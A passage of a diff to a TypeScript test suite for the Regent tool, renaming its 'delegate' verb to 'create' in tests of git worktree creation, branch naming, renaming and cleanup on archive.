@@ -16,8 +16,8 @@ import * as Exit from "effect/Exit";
 import * as Fiber from "effect/Fiber";
 import * as Scope from "effect/Scope";
 import type { PayloadOf } from "../src/engine/Operation.ts";
-import type { ThreadDelegate } from "../src/threads/operations.ts";
-import { type DelegateFixture, gitIn, setupDelegate, single } from "./delegateFixture.ts";
+import type { ThreadCreate } from "../src/threads/operations.ts";
+import { type CreateFixture, gitIn, setupCreate, single, createdThread } from "./createFixture.ts";
 import type { FakeProcess } from "./fakeDriver.ts";
 import { makeCli } from "./cliInProcess.ts";
 import { crashImage, rejected, tempStateDir } from "./harness.ts";
@@ -28,16 +28,16 @@ import { claimHere } from "../src/attach/wrapper.ts";
 const real = (path: string) => NodeFS.realpathSync(path);
 
 /**
- * The user's delegate of one target in alpha, as the daemon's command answers it: these tests watch an
- * isolated workspace while it is still `creating`, which the delegate verb waits past.
+ * The user's create of one target in alpha, as the daemon's command answers it: these tests watch an
+ * isolated workspace while it is still `creating`, which the create verb waits past.
  */
-const startDelegate = (
-  fixture: Pick<DelegateFixture["world"], "dispatch">,
-  payload: Omit<PayloadOf<typeof ThreadDelegate>, "project">,
+const startCreate = (
+  fixture: Pick<CreateFixture["world"], "dispatch">,
+  payload: Omit<PayloadOf<typeof ThreadCreate>, "project">,
   parentId?: string,
 ) =>
   fixture
-    .dispatch("thread.delegate", { project: "alpha", ...payload }, parentId)
+    .dispatch("thread.create", { project: "alpha", ...payload }, parentId)
     .pipe(Effect.map(single));
 const TEST_PATH = process.env["PATH"] ?? "";
 
@@ -48,7 +48,7 @@ const field = (text: string, key: string) =>
     .find((line) => line.startsWith(`${key}: `))
     ?.slice(key.length + 2);
 
-const piParent = (fixture: DelegateFixture, name = "lead") =>
+const piParent = (fixture: CreateFixture, name = "lead") =>
   Effect.gen(function* () {
     const thread = (yield* fixture.world.verbs.human.create({
       where: { project: "alpha" },
@@ -66,10 +66,10 @@ const piTurn = (process: FakeProcess, text: string) =>
     yield* process.handled;
   });
 
-/** The user's isolated delegate, once its workspace has settled. */
-const delegateIsolated = (fixture: DelegateFixture, payload: Record<string, unknown> = {}) =>
+/** The user's isolated create, once its workspace has settled. */
+const createIsolated = (fixture: CreateFixture, payload: Record<string, unknown> = {}) =>
   Effect.gen(function* () {
-    const started = yield* startDelegate(fixture.world, {
+    const started = yield* startCreate(fixture.world, {
       task: "Work in your own checkout.",
       isolation: "isolated",
       ...payload,
@@ -157,15 +157,15 @@ const fakeWt = (bin: string) =>
 
 describe("git-worktree", () => {
   it.effect(
-    "an isolated delegate creates a sibling worktree on a new branch from the parent's HEAD, and the child runs there",
+    "an isolated create creates a sibling worktree on a new branch from the parent's HEAD, and the child runs there",
     () =>
       Effect.gen(function* () {
-        const fixture = yield* setupDelegate({ git: true });
+        const fixture = yield* setupCreate({ git: true });
         const parent = yield* piParent(fixture);
         const head = gitIn(fixture.alpha, "rev-parse", "HEAD");
         // Uncommitted edits in the parent's workspace stay out of the child's.
         NodeFS.writeFileSync(NodePath.join(fixture.alpha, "draft.txt"), "not committed\n");
-        const reply = yield* parent.link.delegate({ task: "Fix it.", isolation: "isolated" });
+        const reply = yield* parent.link.create({ task: "Fix it.", isolation: "isolated" });
         expect(reply.isError).toBe(false);
         const path = NodePath.join(real(NodePath.dirname(fixture.alpha)), "alpha.general-1");
         expect(field(reply.text, "workspace")).toBe(`${path} (isolated, branch general-1)`);
@@ -193,7 +193,7 @@ describe("git-worktree", () => {
         NodeFS.writeFileSync(NodePath.join(path, "work.txt"), "done\n");
         gitIn(path, "add", ".");
         gitIn(path, "commit", "-q", "-m", "work");
-        const grand = yield* childLink.delegate({ task: "Review.", isolation: "isolated" });
+        const grand = yield* childLink.create({ task: "Review.", isolation: "isolated" });
         expect(grand.isError).toBe(false);
         const grandPath = NodePath.join(real(NodePath.dirname(fixture.alpha)), "alpha.general-2");
         expect(gitIn(grandPath, "rev-parse", "HEAD")).toBe(gitIn(path, "rev-parse", "HEAD"));
@@ -201,12 +201,12 @@ describe("git-worktree", () => {
   );
 
   it.effect(
-    "a taken branch name gets a numeric suffix, and the user's delegate starts from the project's HEAD",
+    "a taken branch name gets a numeric suffix, and the user's create starts from the project's HEAD",
     () =>
       Effect.gen(function* () {
-        const fixture = yield* setupDelegate({ git: true });
+        const fixture = yield* setupCreate({ git: true });
         gitIn(fixture.alpha, "branch", "impl");
-        const { started, settled } = yield* delegateIsolated(fixture, { name: "impl" });
+        const { started, settled } = yield* createIsolated(fixture, { name: "impl" });
         expect(started.workspace).toMatchObject({
           isolation: "isolated",
           provider: "git-worktree",
@@ -233,7 +233,7 @@ describe("git-worktree", () => {
     "a role whose isolation is isolated gets its own workspace through every entry point (#720)",
     () =>
       Effect.gen(function* () {
-        const fixture = yield* setupDelegate({
+        const fixture = yield* setupCreate({
           git: true,
           roles: { griller: 'isolation = "isolated"\n' },
         });
@@ -253,32 +253,25 @@ describe("git-worktree", () => {
         const { run } = makeCli(fixture.world);
         const head = gitIn(fixture.alpha, "rev-parse", "HEAD").slice(0, 12);
 
-        // `regent new --role`: the user's Thread, which reports the workspace it made.
-        const made = yield* run(["new", "--project", "alpha", "--role", "griller"]);
+        // `regent create --role`: the user's Thread, which reports the workspace it made.
+        const made = yield* run(["create", "--project", "alpha", "--role", "griller"]);
         expect(made.stderr).toBe("");
         expect(made.stdout).toContain(
           `Workspace: ${sibling("griller-1")} (isolated, branch griller-1). Its branch griller-1 starts from the project's HEAD commit (${head}). Uncommitted edits stay out of it.\n`,
         );
         yield* isolatedAt("griller-1");
 
-        // `regent delegate --role`.
-        const delegated = yield* run([
-          "delegate",
-          "--project",
-          "alpha",
-          "--role",
-          "griller",
-          "Go.",
-        ]);
-        expect(delegated.stderr).toBe("");
+        // `regent create --role`.
+        const spawned = yield* run(["create", "--project", "alpha", "--role", "griller", "Go."]);
+        expect(spawned.stderr).toBe("");
         yield* isolatedAt("griller-2");
 
-        // `regent_delegate`, with one target and as a batch.
+        // `regent_create`, with one target and as a batch.
         const parent = yield* piParent(fixture);
-        const one = yield* parent.link.delegate({ task: "Go.", role: "griller" });
+        const one = yield* parent.link.create({ task: "Go.", role: "griller" });
         expect(one.isError, one.text).toBe(false);
         yield* isolatedAt("griller-3");
-        const many = yield* parent.link.delegate({
+        const many = yield* parent.link.create({
           targets: [
             { task: "One.", role: "griller" },
             { task: "Two.", role: "griller" },
@@ -290,7 +283,7 @@ describe("git-worktree", () => {
 
         // The user may ask for the shared checkout, and for an isolated workspace from any role.
         const shared = yield* run([
-          "new",
+          "create",
           "--project",
           "alpha",
           "--role",
@@ -301,7 +294,7 @@ describe("git-worktree", () => {
         expect(shared.stdout).toContain(`Workspace: ${real(fixture.alpha)} (shared).\n`);
         expect((yield* fixture.regent.show("griller-6")).workspace.provider).toBe("shared");
         expect(
-          (yield* run(["new", "--project", "alpha", "--name", "own", "--isolation", "isolated"]))
+          (yield* run(["create", "--project", "alpha", "--name", "own", "--isolation", "isolated"]))
             .stderr,
         ).toBe("");
         yield* isolatedAt("own");
@@ -310,8 +303,8 @@ describe("git-worktree", () => {
 
   it.effect("a multi-repo project's workspace is one directory with a worktree of each repo", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({ git: { repos: ["api", "web"] } });
-      const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+      const fixture = yield* setupCreate({ git: { repos: ["api", "web"] } });
+      const { settled } = yield* createIsolated(fixture, { name: "impl" });
       const path = NodePath.join(real(NodePath.dirname(fixture.alpha)), "alpha.impl");
       expect(settled).toMatchObject({ state: "ready", path });
       for (const repo of ["api", "web"]) {
@@ -333,9 +326,9 @@ describe("git-worktree", () => {
 });
 
 describe("a Thread's name and its branch stay equal (#780)", () => {
-  it.effect("regent new on a taken branch names the Thread as its suffixed branch", () =>
+  it.effect("regent create on a taken branch names the Thread as its suffixed branch", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({
+      const fixture = yield* setupCreate({
         git: true,
         roles: { griller: 'isolation = "isolated"\n' },
       });
@@ -343,7 +336,7 @@ describe("a Thread's name and its branch stay equal (#780)", () => {
       gitIn(fixture.alpha, "branch", "griller-1");
       const { run } = makeCli(fixture.world);
       const made = yield* run([
-        "new",
+        "create",
         "--project",
         "alpha",
         "--name",
@@ -357,15 +350,15 @@ describe("a Thread's name and its branch stay equal (#780)", () => {
       expect((yield* fixture.regent.show("fix-2")).workspace.branch).toBe("fix-2");
       // A generated name moves to the next free counter, and skips a live Thread's name.
       yield* fixture.world.verbs.human.create({ where: { project: "alpha" }, name: "griller-2" });
-      expect((yield* run(["new", "--project", "alpha", "--role", "griller"])).stderr).toBe("");
+      expect((yield* run(["create", "--project", "alpha", "--role", "griller"])).stderr).toBe("");
       expect((yield* fixture.regent.show("griller-3")).workspace.branch).toBe("griller-3");
     }).pipe(Effect.scoped),
   );
 
   it.effect("rename renames a branch Regent made in every repo, and archive then finds it", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({ git: { repos: ["api", "web"] } });
-      const { settled } = yield* delegateIsolated(fixture, { name: "fix" });
+      const fixture = yield* setupCreate({ git: { repos: ["api", "web"] } });
+      const { settled } = yield* createIsolated(fixture, { name: "fix" });
       const { run } = makeCli(fixture.world);
       const renamed = yield* run(["rename", "alpha:fix", "login"]);
       expect(renamed.stderr).toBe("");
@@ -394,14 +387,14 @@ describe("a Thread's name and its branch stay equal (#780)", () => {
 
   it.effect("rename keeps a pushed or adopted branch, says so, and show lists it", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({ git: true });
+      const fixture = yield* setupCreate({ git: true });
       const remote = NodePath.join(NodePath.dirname(fixture.alpha), "remote.git");
       gitIn(NodePath.dirname(fixture.alpha), "init", "-q", "--bare", remote);
       gitIn(fixture.alpha, "remote", "add", "origin", remote);
-      const pushed = yield* delegateIsolated(fixture, { name: "fix" });
+      const pushed = yield* createIsolated(fixture, { name: "fix" });
       gitIn(pushed.settled.path, "push", "-q", "-u", "origin", "fix");
       gitIn(fixture.alpha, "branch", "feat/x");
-      yield* delegateIsolated(fixture, { name: "adopt", branch: "feat/x" });
+      yield* createIsolated(fixture, { name: "adopt", branch: "feat/x" });
       const { run } = makeCli(fixture.world);
 
       const kept = yield* run(["rename", "alpha:fix", "login"]);
@@ -420,8 +413,8 @@ describe("a Thread's name and its branch stay equal (#780)", () => {
 
   it.effect("rename refuses a name taken as a branch, and --project names the address", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({ git: true });
-      yield* delegateIsolated(fixture, { name: "fix" });
+      const fixture = yield* setupCreate({ git: true });
+      yield* createIsolated(fixture, { name: "fix" });
       gitIn(fixture.alpha, "branch", "login");
       const { run } = makeCli(fixture.world);
       const taken = yield* run(["rename", "alpha:fix", "login"]);
@@ -443,10 +436,10 @@ describe("branch deletion", () => {
     "workspace rm --force removes a dirty checkout and keeps its branch, merged or not (#752)",
     () =>
       Effect.gen(function* () {
-        const fixture = yield* setupDelegate({ git: true });
-        const unmerged = yield* delegateIsolated(fixture, { name: "impl" });
+        const fixture = yield* setupCreate({ git: true });
+        const unmerged = yield* createIsolated(fixture, { name: "impl" });
         commitFile(unmerged.settled.path, "feature.txt", "feature\n");
-        const merged = yield* delegateIsolated(fixture, { name: "done" });
+        const merged = yield* createIsolated(fixture, { name: "done" });
         for (const { settled } of [unmerged, merged]) {
           NodeFS.writeFileSync(NodePath.join(settled.path, "scratch.txt"), "unsaved\n");
           yield* fixture.world.regent.archive(settled.threadId);
@@ -463,8 +456,8 @@ describe("branch deletion", () => {
 
   it.effect("each repo's branch is deleted or kept by its own merged state (#752)", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({ git: { repos: ["api", "web"] } });
-      const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+      const fixture = yield* setupCreate({ git: { repos: ["api", "web"] } });
+      const { settled } = yield* createIsolated(fixture, { name: "impl" });
       commitFile(NodePath.join(settled.path, "web"), "feature.txt", "feature\n");
 
       yield* fixture.world.regent.archive(settled.threadId);
@@ -479,12 +472,12 @@ describe("branch deletion", () => {
 
   it.effect("a --branch that is the workspace base never counts as merged into itself (#752)", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({
+      const fixture = yield* setupCreate({
         git: true,
         project: '[workspace]\nbase = "develop"\n',
       });
       gitIn(fixture.alpha, "branch", "develop");
-      const { settled } = yield* delegateIsolated(fixture, { name: "impl", branch: "develop" });
+      const { settled } = yield* createIsolated(fixture, { name: "impl", branch: "develop" });
       commitFile(settled.path, "feature.txt", "feature\n");
 
       yield* fixture.world.regent.archive(settled.threadId);
@@ -500,8 +493,8 @@ describe("branch deletion", () => {
 describe("cleanup on archive", () => {
   it.effect("removes a clean, merged workspace and deletes its branch", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({ git: true });
-      const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+      const fixture = yield* setupCreate({ git: true });
+      const { settled } = yield* createIsolated(fixture, { name: "impl" });
       NodeFS.writeFileSync(NodePath.join(settled.path, "feature.txt"), "feature\n");
       gitIn(settled.path, "add", ".");
       gitIn(settled.path, "commit", "-q", "-m", "feature");
@@ -522,8 +515,8 @@ describe("cleanup on archive", () => {
     "keeps a dirty workspace with an attention item, and workspace rm --force removes it",
     () =>
       Effect.gen(function* () {
-        const fixture = yield* setupDelegate({ git: true });
-        const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+        const fixture = yield* setupCreate({ git: true });
+        const { settled } = yield* createIsolated(fixture, { name: "impl" });
         NodeFS.writeFileSync(NodePath.join(settled.path, "scratch.txt"), "unsaved\n");
 
         yield* fixture.world.regent.archive(settled.threadId);
@@ -581,8 +574,8 @@ describe("cleanup on archive", () => {
     "keeps a clean workspace whose branch is neither merged nor pushed; workspace rm removes it and keeps the branch",
     () =>
       Effect.gen(function* () {
-        const fixture = yield* setupDelegate({ git: true });
-        const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+        const fixture = yield* setupCreate({ git: true });
+        const { settled } = yield* createIsolated(fixture, { name: "impl" });
         NodeFS.writeFileSync(NodePath.join(settled.path, "feature.txt"), "feature\n");
         gitIn(settled.path, "add", ".");
         gitIn(settled.path, "commit", "-q", "-m", "feature");
@@ -605,9 +598,9 @@ describe("cleanup on archive", () => {
     "checks out an existing --branch, which removing keeps while unmerged and deletes once merged (#752)",
     () =>
       Effect.gen(function* () {
-        const fixture = yield* setupDelegate({ git: true });
+        const fixture = yield* setupCreate({ git: true });
         gitIn(fixture.alpha, "branch", "existing");
-        const { started, settled } = yield* delegateIsolated(fixture, {
+        const { started, settled } = yield* createIsolated(fixture, {
           name: "impl",
           branch: "existing",
         });
@@ -628,7 +621,7 @@ describe("cleanup on archive", () => {
 
         // Merged: the next adopter's workspace goes with its branch, as a branch Regent made does.
         gitIn(fixture.alpha, "merge", "-q", "--ff-only", "existing");
-        const again = yield* delegateIsolated(fixture, { name: "again", branch: "existing" });
+        const again = yield* createIsolated(fixture, { name: "again", branch: "existing" });
         yield* fixture.world.regent.archive(again.settled.threadId);
         expect(yield* fixture.regent.settled(again.settled.threadId)).toMatchObject({
           state: "removed",
@@ -638,22 +631,24 @@ describe("cleanup on archive", () => {
   );
 
   it.effect(
-    "regent new --branch adopts a worktree already on it, which archive removes once merged (#756)",
+    "regent create --branch adopts a worktree already on it, which archive removes once merged (#756)",
     () =>
       Effect.gen(function* () {
-        const fixture = yield* setupDelegate({ git: true });
+        const fixture = yield* setupCreate({ git: true });
         const mine = `${fixture.alpha}-mine`;
         gitIn(fixture.alpha, "worktree", "add", "-q", "-b", "feat", mine);
         const path = NodeFS.realpathSync(mine);
         commitFile(path, "feature.txt", "feature\n");
-        const created = yield* fixture.world.dispatch("thread.create", {
-          cwd: path,
-          name: "impl",
-          isolation: "isolated",
-          branch: "feat",
-        });
-        expect(created.workspaceNote).toContain(`the existing worktree at ${path}`);
-        expect(yield* fixture.regent.settled(created.id)).toMatchObject({
+        const created = single(
+          yield* fixture.world.dispatch("thread.create", {
+            cwd: path,
+            name: "impl",
+            isolation: "isolated",
+            branch: "feat",
+          }),
+        );
+        expect(created.workspace.note).toContain(`the existing worktree at ${path}`);
+        expect(yield* fixture.regent.settled(created.thread.id)).toMatchObject({
           state: "ready",
           path,
           branch: "feat",
@@ -663,16 +658,18 @@ describe("cleanup on archive", () => {
         expect(shown.workspace).toMatchObject({ path, branch: "feat" });
 
         gitIn(fixture.alpha, "merge", "-q", "--ff-only", "feat");
-        yield* fixture.world.regent.archive(created.id);
-        expect(yield* fixture.regent.settled(created.id)).toMatchObject({ state: "removed" });
+        yield* fixture.world.regent.archive(created.thread.id);
+        expect(yield* fixture.regent.settled(created.thread.id)).toMatchObject({
+          state: "removed",
+        });
         expect(NodeFS.existsSync(path)).toBe(false);
         expect(branches(fixture.alpha)).toEqual(["main"]);
       }).pipe(Effect.scoped),
   );
 
-  it.effect("refuses a shared regent new run from a linked worktree of the project (#756)", () =>
+  it.effect("refuses a shared regent create run from a linked worktree of the project (#756)", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({ git: true });
+      const fixture = yield* setupCreate({ git: true });
       const mine = `${fixture.alpha}-mine`;
       gitIn(fixture.alpha, "worktree", "add", "-q", "-b", "feat", mine);
       NodeFS.mkdirSync(NodePath.join(mine, "sub"));
@@ -681,25 +678,27 @@ describe("cleanup on archive", () => {
         fixture.world.dispatch("thread.create", { cwd: NodePath.join(mine, "sub"), name: "x" }),
       );
       expect(refused.error.message).toBe(
-        `${path} is a worktree of project alpha, and a shared Thread would run in the project's root, ${NodeFS.realpathSync(fixture.alpha)}, not there. To run in this worktree, give --isolation isolated --branch feat. To run in the root, run regent new from there, or give --project alpha.`,
+        `${path} is a worktree of project alpha, and a shared Thread would run in the project's root, ${NodeFS.realpathSync(fixture.alpha)}, not there. To run in this worktree, give --isolation isolated --branch feat. To run in the root, run regent create from there, or give --project alpha.`,
       );
       yield* fixture.world.drain();
       expect(yield* fixture.regent.list()).toEqual([]);
       // Naming the project chooses its root.
-      const named = yield* fixture.world.dispatch("thread.create", {
-        cwd: path,
-        project: "alpha",
-        name: "lead",
-      });
+      const named = createdThread(
+        yield* fixture.world.dispatch("thread.create", {
+          cwd: path,
+          project: "alpha",
+          name: "lead",
+        }),
+      );
       expect((yield* fixture.regent.show(named.id)).cwd).toBe(NodeFS.realpathSync(fixture.alpha));
     }).pipe(Effect.scoped),
   );
 
   it.effect(
-    "refuses a shared regent new from a worktree without suggesting isolation where the project cannot isolate (#758)",
+    "refuses a shared regent create from a worktree without suggesting isolation where the project cannot isolate (#758)",
     () =>
       Effect.gen(function* () {
-        const fixture = yield* setupDelegate({
+        const fixture = yield* setupCreate({
           git: true,
           project: 'workspace_provider = "shared"',
         });
@@ -710,7 +709,7 @@ describe("cleanup on archive", () => {
           fixture.world.dispatch("thread.create", { cwd: path, name: "x" }),
         );
         expect(refused.error.message).toBe(
-          `${path} is a worktree of project alpha, and a shared Thread would run in the project's root, ${NodeFS.realpathSync(fixture.alpha)}, not there. Project alpha uses workspace_provider = "shared", so no Thread can run in this worktree. To run in the root, run regent new from there, or give --project alpha.`,
+          `${path} is a worktree of project alpha, and a shared Thread would run in the project's root, ${NodeFS.realpathSync(fixture.alpha)}, not there. Project alpha uses workspace_provider = "shared", so no Thread can run in this worktree. To run in the root, run regent create from there, or give --project alpha.`,
         );
         yield* fixture.world.drain();
         expect(yield* fixture.regent.list()).toEqual([]);
@@ -719,13 +718,13 @@ describe("cleanup on archive", () => {
 
   it.effect("refuses --branch for a Thread with shared isolation (#750)", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({ git: true });
+      const fixture = yield* setupCreate({ git: true });
       const refused = yield* rejected(
-        startDelegate(fixture.world, { task: "Go.", isolation: "shared", branch: "feat/x" }),
+        startCreate(fixture.world, { task: "Go.", isolation: "shared", branch: "feat/x" }),
       );
       expect(refused.error.message).toContain("shared isolation works on its parent's branch");
       const bad = yield* rejected(
-        startDelegate(fixture.world, { task: "Go.", isolation: "isolated", branch: "a:b" }),
+        startCreate(fixture.world, { task: "Go.", isolation: "isolated", branch: "a:b" }),
       );
       expect(bad.error.message).toContain('"a:b" is not a valid branch name');
       expect(yield* fixture.regent.list()).toEqual([]);
@@ -734,11 +733,11 @@ describe("cleanup on archive", () => {
 
   it.effect("removes a clean workspace whose branch is pushed, and keeps the branch", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({ git: true });
+      const fixture = yield* setupCreate({ git: true });
       const remote = NodePath.join(yield* tempStateDir, "remote.git");
       gitIn(NodePath.dirname(remote), "init", "-q", "--bare", remote);
       gitIn(fixture.alpha, "remote", "add", "origin", remote);
-      const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+      const { settled } = yield* createIsolated(fixture, { name: "impl" });
       NodeFS.writeFileSync(NodePath.join(settled.path, "feature.txt"), "feature\n");
       gitIn(settled.path, "add", ".");
       gitIn(settled.path, "commit", "-q", "-m", "feature");
@@ -755,11 +754,11 @@ describe("cleanup on archive", () => {
     "removes a squash-merged workspace and deletes its branch, with its remote branch deleted and pruned",
     () =>
       Effect.gen(function* () {
-        const fixture = yield* setupDelegate({ git: true });
+        const fixture = yield* setupCreate({ git: true });
         const remote = NodePath.join(yield* tempStateDir, "remote.git");
         gitIn(NodePath.dirname(remote), "init", "-q", "--bare", remote);
         gitIn(fixture.alpha, "remote", "add", "origin", remote);
-        const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+        const { settled } = yield* createIsolated(fixture, { name: "impl" });
         commitFile(settled.path, "feature.txt", "feature\n");
         commitFile(settled.path, "feature.txt", "feature, reviewed\n");
         gitIn(settled.path, "push", "-q", "origin", "impl");
@@ -783,8 +782,8 @@ describe("cleanup on archive", () => {
     "counts a branch squash-merged after the base moved on with other files as merged (merge-tree)",
     () =>
       Effect.gen(function* () {
-        const fixture = yield* setupDelegate({ git: true });
-        const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+        const fixture = yield* setupCreate({ git: true });
+        const { settled } = yield* createIsolated(fixture, { name: "impl" });
         commitFile(settled.path, "feature.txt", "feature\n");
         commitFile(fixture.alpha, "other.txt", "landed first\n");
         squashMerge(fixture.alpha, "impl");
@@ -800,8 +799,8 @@ describe("cleanup on archive", () => {
     "counts a branch squash-merged before the base changed the same lines again as merged (patch-id)",
     () =>
       Effect.gen(function* () {
-        const fixture = yield* setupDelegate({ git: true });
-        const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+        const fixture = yield* setupCreate({ git: true });
+        const { settled } = yield* createIsolated(fixture, { name: "impl" });
         commitFile(settled.path, "README.md", "hello, feature\n");
         squashMerge(fixture.alpha, "impl");
         commitFile(fixture.alpha, "README.md", "hello, feature, revised\n");
@@ -816,8 +815,8 @@ describe("cleanup on archive", () => {
     "keeps a branch whose commits the base doesn't contain, after the base moved on and squash-merged other work",
     () =>
       Effect.gen(function* () {
-        const fixture = yield* setupDelegate({ git: true });
-        const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+        const fixture = yield* setupCreate({ git: true });
+        const { settled } = yield* createIsolated(fixture, { name: "impl" });
         commitFile(settled.path, "feature.txt", "feature\n");
         squashMerge(fixture.alpha, "impl");
         commitFile(settled.path, "follow-up.txt", "not merged\n");
@@ -835,8 +834,8 @@ describe("cleanup on archive", () => {
     "keeps a branch whose non-UTF-8 change differs from the base's change to the same line",
     () =>
       Effect.gen(function* () {
-        const fixture = yield* setupDelegate({ git: true });
-        const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+        const fixture = yield* setupCreate({ git: true });
+        const { settled } = yield* createIsolated(fixture, { name: "impl" });
         // Decoded as UTF-8, both bytes become U+FFFD and the patch-ids would match.
         commitFile(settled.path, "README.md", Buffer.from([0xfe, 0x0a]));
         commitFile(fixture.alpha, "README.md", Buffer.from([0xff, 0x0a]));
@@ -849,8 +848,8 @@ describe("cleanup on archive", () => {
 
   it.effect("workspace rm without --force deletes a branch squash-merged after archive", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({ git: true });
-      const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+      const fixture = yield* setupCreate({ git: true });
+      const { settled } = yield* createIsolated(fixture, { name: "impl" });
       commitFile(settled.path, "feature.txt", "feature\n");
       yield* fixture.world.regent.archive(settled.threadId);
       expect(yield* fixture.regent.settled(settled.threadId)).toMatchObject({ state: "kept" });
@@ -865,12 +864,12 @@ describe("cleanup on archive", () => {
 
   it.effect("archiving a parent cleans up its isolated child's workspace in the cascade", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({ git: true });
+      const fixture = yield* setupCreate({ git: true });
       const lead = (yield* fixture.world.verbs.human.create({
         where: { project: "alpha" },
         name: "lead",
       })).thread;
-      const started = yield* startDelegate(
+      const started = yield* startCreate(
         fixture.world,
         { task: "Go.", name: "impl", isolation: "isolated" },
         lead.id,
@@ -888,8 +887,8 @@ describe("cleanup on archive", () => {
 
   it.effect("never removes a shared workspace, and workspace rm refuses one", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({ git: true });
-      const result = yield* startDelegate(fixture.world, { task: "Share." });
+      const fixture = yield* setupCreate({ git: true });
+      const result = yield* startCreate(fixture.world, { task: "Share." });
       expect(result.workspace).toMatchObject({ isolation: "shared", state: "ready" });
       yield* fixture.world.regent.archive(result.thread.id);
       expect(NodeFS.existsSync(fixture.alpha)).toBe(true);
@@ -900,8 +899,8 @@ describe("cleanup on archive", () => {
 
   it.effect("workspace rm refuses a live Thread's workspace", () =>
     Effect.gen(function* () {
-      const fixture = yield* setupDelegate({ git: true });
-      const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+      const fixture = yield* setupCreate({ git: true });
+      const { settled } = yield* createIsolated(fixture, { name: "impl" });
       const refused = yield* rejected(fixture.regent.removeWorkspace(settled.threadId));
       expect(refused.error.message).toContain("Archive it first");
       expect(NodeFS.existsSync(settled.path)).toBe(true);
@@ -934,11 +933,11 @@ describe("the command provider", () => {
             'echo "$target"',
           ].join("\n"),
         );
-        const fixture = yield* setupDelegate({
+        const fixture = yield* setupCreate({
           git: true,
           project: commandProject(bin, `sh ${create}`),
         });
-        const { started, settled } = yield* delegateIsolated(fixture, { name: "impl" });
+        const { started, settled } = yield* createIsolated(fixture, { name: "impl" });
         const suggested = NodePath.join(real(NodePath.dirname(fixture.alpha)), "alpha.impl");
         expect(started.workspace).toMatchObject({ provider: "command", state: "creating" });
         expect(settled).toMatchObject({ state: "ready", path: `${suggested}-custom` });
@@ -966,7 +965,7 @@ describe("the command provider", () => {
   );
 
   it.effect(
-    "a failing create fails the delegate with its stderr tail, rolls back, and leaves no Thread",
+    "a failing create fails the create with its stderr tail, rolls back, and leaves no Thread",
     () =>
       Effect.gen(function* () {
         const bin = yield* tempStateDir;
@@ -979,18 +978,18 @@ describe("the command provider", () => {
             "exit 3",
           ].join("\n"),
         );
-        const fixture = yield* setupDelegate({
+        const fixture = yield* setupCreate({
           git: true,
           project: commandProject(bin, `sh ${create}`),
         });
         const parent = yield* piParent(fixture);
-        const reply = yield* parent.link.delegate({
+        const reply = yield* parent.link.create({
           task: "Go.",
           name: "impl",
           isolation: "isolated",
         });
         expect(reply.isError).toBe(true);
-        expect(reply.text).toContain("regent_delegate failed, and no child was created");
+        expect(reply.text).toContain("regent_create failed, and no child was created");
         expect(reply.text).toContain("exited with code 3: disk quota exceeded");
         expect((yield* fixture.regent.list()).map((thread) => thread.name)).toEqual(["lead"]);
         // Rolled back: no worktree, no branch.
@@ -1017,11 +1016,11 @@ describe("the command provider", () => {
         "create.sh",
         'mkdir -p "$REGENT_WORKSPACE_SUGGESTED_PATH" && echo "$REGENT_WORKSPACE_SUGGESTED_PATH"',
       );
-      const fixture = yield* setupDelegate({
+      const fixture = yield* setupCreate({
         git: true,
         project: commandProject(bin, `sh ${create}`),
       });
-      const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+      const { settled } = yield* createIsolated(fixture, { name: "impl" });
       expect(settled.state).toBe("failed");
       expect(settled.reason).toContain("has no git worktree on impl there");
       const shown = yield* fixture.regent.show(settled.threadId);
@@ -1029,16 +1028,16 @@ describe("the command provider", () => {
     }).pipe(Effect.scoped),
   );
 
-  it.effect("a create command past its timeout is killed and fails the delegate", () =>
+  it.effect("a create command past its timeout is killed and fails the create", () =>
     Effect.gen(function* () {
       const bin = yield* tempStateDir;
       const create = script(bin, "create.sh", "sleep 30");
-      const fixture = yield* setupDelegate({
+      const fixture = yield* setupCreate({
         git: true,
         project: commandProject(bin, `sh ${create}`),
         workspaces: { timeoutMs: 200 },
       });
-      const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
+      const { settled } = yield* createIsolated(fixture, { name: "impl" });
       expect(settled.state).toBe("failed");
       expect(settled.reason).toContain("timed out");
     }).pipe(Effect.scoped),
@@ -1061,11 +1060,11 @@ describe("cleanup races and checks", () => {
           'echo "$REGENT_WORKSPACE_SUGGESTED_PATH"',
         ].join("\n"),
       );
-      const fixture = yield* setupDelegate({
+      const fixture = yield* setupCreate({
         git: true,
         project: `workspace_provider = "command"\n[workspace]\ncreate = "sh ${create}"\nremove = "git -C \\"$REGENT_PROJECT_ROOT\\" worktree remove \\"$REGENT_WORKSPACE_PATH\\""\n`,
       });
-      const started = yield* startDelegate(fixture.world, {
+      const started = yield* startCreate(fixture.world, {
         task: "Go.",
         name: "impl",
         isolation: "isolated",
@@ -1098,11 +1097,11 @@ describe("cleanup races and checks", () => {
           "remove.sh",
           'rm -rf "$REGENT_WORKSPACE_PATH" && git -C "$REGENT_PROJECT_ROOT" worktree prune',
         );
-        const fixture = yield* setupDelegate({
